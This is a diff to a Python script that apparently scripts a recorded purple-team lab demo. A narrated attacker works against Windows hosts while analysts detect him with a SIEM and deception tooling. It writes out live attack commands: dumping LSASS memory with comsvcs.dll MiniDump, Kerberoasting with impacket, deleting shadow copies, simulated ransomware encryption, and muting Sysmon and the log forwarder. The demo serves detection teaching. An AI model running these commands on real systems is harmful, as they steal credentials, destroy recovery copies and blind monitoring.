@@ -173,16 +173,23 @@ def s02_entry():
     return b
 
 
+def by_hand(test):
+    """Note the UTC start of a step typed outside Atomic Red Team, before it is typed (off camera)."""
+    return hidden([{"do": "prep", "cmd": f"mkdir -p ~/case/extra; date -u +%FT%TZ > ~/case/extra/{test}.at"}])
+
+
 def s03_memory():
     b = red("The fast way", "He needs a name the domain knows. Names are kept in one process: LSASS.")
-    b += rdp(["cls", "$p=(Get-Process lsass).Id",
-              "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump $p C:\\Windows\\Temp\\lsass.dmp full"], hold=6)
-    b += red("The door is guarded", "The antivirus cut him off at the word. A careful man does not push a guarded door twice.", status="BLOCKED")
-    b += rdp(["cls", "Get-MpThreatDetection | Sort-Object InitialDetectionTime | "
-              "Select-Object -Last 1 ThreatID, @{n='Action';e={$_.RemediationAction}}, InitialDetectionTime | Format-List"], hold=7)
-    b += hidden([{"do": "run", "session": "analyst", "win": ANALYST,
-                  "cmd": "mkdir -p ~/case/extra; date -u +%FT%TZ > ~/case/extra/T1003.001-2.at"}])
-    b += expect("index=defender host=FS01 (EventCode=1116 OR EventCode=1117 OR \"<EventID>1116</EventID>\" OR \"<EventID>1117</EventID>\") _time>={t0}", 210)
+    b += rdp(["cls", "$p=(Get-Process lsass).Id"], hold=2) + by_hand("T1003.001-2")
+    b += rdp(["rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump $p C:\\Windows\\Temp\\lsass.dmp full"], hold=9)
+    b += expect("index=defender host=FS01 \"lsass.dmp\" \"Quarantine\" _time>={t0}", 240)
+    b += red("The guard was awake", "The dump was written. Then the antivirus took it out of his hands.", status="BLOCKED")
+    b += rdp(["cls", "Test-Path C:\\Windows\\Temp\\lsass.dmp",
+              "Get-WinEvent -FilterHashtable @{LogName='Microsoft-Windows-Windows Defender/Operational';Id=1117} -MaxEvents 4 | "
+              "% { $x=[xml]$_.ToXml(); $d=$x.Event.EventData.Data; '{0:HH:mm:ss}  {1}  {2}' -f $_.TimeCreated, "
+              "($d | ? Name -eq 'Threat Name').'#text', ($d | ? Name -eq 'Action Name').'#text' }"], hold=8)
+    b += red("The guard was awake", "A careful man does not push a guarded door twice.")
+    b += wait(4)
     return b
 
 
@@ -195,11 +202,10 @@ def s04_bait():
     b += red("The quiet way", "The second password is an employee's. The domain answers its people, even from outside.")
     b += kali("cd ~/op && impacket-getTGT \"lab.local/n.salem:$(cat ~/.loot/lab)\" -dc-ip 192.168.56.129 2>&1 | tail -2", hold=6, must="Saving ticket")
     b += red("A ticket for every service", "One roastable ticket per service account, each crackable offline at home.")
+    b += by_hand("T1558.003-5")
     b += kali("export KRB5CCNAME=~/op/n.salem.ccache; for s in " + " ".join(SPNS) +
               "; do impacket-getST -k -no-pass -spn $s lab.local/n.salem -dc-ip 192.168.56.129 "
               ">/dev/null 2>&1 && echo \"  ticket  $s\"; done", hold=9, must="ticket  MSSQLSvc")
-    b += hidden([{"do": "run", "session": "analyst", "win": ANALYST,
-                  "cmd": "mkdir -p ~/case/extra; date -u +%FT%TZ > ~/case/extra/T1558.003-5.at"}])
     b += expect("index=wineventlog host=LAB-DC01 \"4769\" svc_sqlreport _time>={t0}", 120)
     b += cue("One of them is not real", "sqlrpt01 was planted by RASD Deceive. No real job ever asks for its ticket.", status="ALERT")
     b += wait(9)
@@ -232,7 +238,7 @@ def s06_dark():
 
 def s07_blow():
     b = red("No way back", "First the way home: the copies the company would recover from.")
-    b += rdp(["cls", "vssadmin list shadows | Select-String 'Copy ID'"], hold=4) + atomic("T1490-1", hold=9, args=" -GetPrereqs")
+    b += rdp(["cls", "vssadmin list shadows | Select-String 'Copy ID'"], hold=4) + atomic("T1490-1", hold=9)
     b += rdp(["vssadmin list shadows | Select-Object -Last 1"], hold=5)
     b += red("The blow", "One hundred files with the .akira ending, and a letter on the desktop.")
     b += rdp(["cls"], hold=1) + atomic("T1486-10", hold=16)
@@ -251,18 +257,17 @@ def s08_silence():
     b += wait(14)
     b += cue("A flat line", "A quiet server still talks. This one stopped in the middle of a sentence.")
     b += wait(7)
-    b += cue("Lights on", "He turns the sensor and the courier back on, and waits for what was held back to arrive.")
+    b += cue("Health", "The last two minutes held against the healthy half hour he kept: what went blind?")
+    b += clear(ANALYST) + analyst(f"{EXPORT} --since=-2m --out now.jsonl", hold=3, must="records written")
+    b += analyst("rasd health now.jsonl --baseline healthy.jsonl > health.txt; grep -A1 -E 'BLIND|DEGRADED' health.txt | cut -c1-128 | sed -n 1,24p; tail -2 health.txt",
+                 hold=13, must="[1-9]\\d* blind")
+    b += cue("Lights on", "He turns the sensor and the courier back on, and asks for what was held back")
     b += rdp(["cls", "wevtutil sl Microsoft-Windows-Sysmon/Operational /e:true; Start-Service SplunkForwarder", "Get-Service SplunkForwarder; cmd /c echo recording again"], hold=7)
     b += sysmon("\"recording again\"", 240)
-    b += hidden(wait(180))
-    b += cue("Health", "First the feeds: with the sensor back, are the SIEM's own sources arriving again?")
-    b += clear(ANALYST) + analyst(f"{EXPORT} --since=-8m --out now.jsonl", hold=3, must="records written")
-    b += analyst("rasd health now.jsonl --baseline healthy.jsonl > health.txt; grep -E 'HEALTHY|DEGRADED|BLIND' health.txt | cut -c1-120 | sed -n 1,12p; tail -2 health.txt",
-                 hold=13, must="[1-9]\\d* healthy")
-    b += cue("Health", "Other hosts kept those indexes fed, so Health raises no false blind, only what it proves.")
-    b += cue("Silence", "Health watched the feeds; Silence watches each detection: which quiet is proof, which blind?")
-    b += clear(ANALYST) + analyst(f"{EXPORT} --since=-130m --out night.jsonl", hold=3, must="records written")
-    b += analyst("rasd silence night.jsonl --profile auto --html silence.html > silence.txt; sed -n '/Breaks in the record/,$p' silence.txt | cut -c1-128 | tail -20",
+    b += hidden(wait(60))
+    b += cue("Silence", "Which quiet is real, and which quiet is only a sensor that was not recording?")
+    b += clear(ANALYST) + analyst(f"{EXPORT} --since=-75m --out night.jsonl", hold=3, must="records written")
+    b += analyst("rasd silence night.jsonl --profile auto --html silence.html > silence.txt; sed -n '/Breaks in the record/,$p' silence.txt | fold -s -w 126 | tail -26",
                  hold=13, must="[1-9]\\d* breaks? in the record")
     b += page("file:///home/analyst/case/silence.html", scrolls=3)
     b += cue("Silence", "The gap has a first minute and a last one. Inside it, no quiet rule counts as proof.", status="BLIND")
@@ -272,7 +277,7 @@ def s08_silence():
 
 def s09_thread():
     b = cue("Pull the thread", "What did the SIEM raise tonight, before the lights went out?")
-    b += hunt("index=rasd_alerts earliest=-90m | table _time detection | sort _time", hold=3)
+    b += hunt("index=rasd_alerts detection=* earliest=-90m | table _time detection | sort _time", hold=3)
     b += hunt_wait("honey_spn", hold=8)
     b += cue("The bait was taken", "One alert nobody can explain away: a ticket for a service that does not exist.", status="ALERT")
     b += wait(6)
